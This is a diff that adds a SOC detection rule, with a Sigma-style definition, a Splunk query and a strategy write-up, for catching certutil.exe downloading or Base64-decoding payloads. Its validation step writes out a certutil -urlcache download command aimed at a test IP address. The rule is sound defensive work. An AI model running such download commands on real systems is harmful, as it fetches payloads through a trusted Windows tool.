@@ -1,0 +1,34 @@
+id: det-012
+title: certutil used to download or decode a file
+status: production
+owner: per-soc-de
+version: 2
+severity: high
+attack: [T1105, T1140]
+datasources: [ls-sysmon]
+tuned: 2027-05-02
+changelog:
+  - { version: 1, date: 2026-10-02, by: per-soc-de, note: "Created: any certutil -urlcache." }
+  - { version: 2, date: 2027-05-02, by: per-soc-de, note: "Ignore -verify -urlfetch (PKI checks by IT) and -hashfile (S18 #9805, S24 #24005)." }
+logsource: { product: windows, category: process_creation }
+detection:
+  certutil:
+    Image|endswith: '\certutil.exe'
+  abuse:
+    CommandLine|contains: ['urlcache', '-split', 'http://', 'https://', '-decode']
+  filter_admin_checks:
+    CommandLine|contains: ['-verify', '-hashfile']
+  condition: certutil and abuse and not filter_admin_checks
+spl: index=sysmon EventID=1 Image="*\\certutil.exe" (CommandLine="*urlcache*" OR CommandLine="*-split*" OR CommandLine="*http://*" OR CommandLine="*https://*" OR CommandLine="*-decode*") NOT (CommandLine="*-verify*" OR CommandLine="*-hashfile*")
+covers: ["certutil downloading|Certutil used to download"]
+thresholds: { precision: 0.9, recall: 1.0 }
+ads:
+  goal: Detect certutil.exe (a signed Windows tool) used to fetch a payload from the internet or decode one from Base64.
+  strategy: certutil process creation with download (urlcache, http) or decode switches, excluding certificate verification and hashing.
+  technical: Sysmon EventID 1. A following network connection from certutil (EventID 3) confirms the download.
+  blindspots: Other download tools (bitsadmin, curl.exe, PowerShell); renamed copies of certutil (match OriginalFileName when the field is available).
+  falsepositives: PKI administrators testing CRL/AIA URLs with -urlfetch (excluded via -verify).
+  validation: certutil -urlcache -split -f http://198.51.100.1/x.txt on a lab host; expect an alert. Simulator — S18 #9802, S24 #24004.
+  priority: High.
+  response: Retrieve the downloaded file and its hash, check what ran it and what it started next, block the URL.
+  resources: "Playbook: Endpoint malware and ransomware."
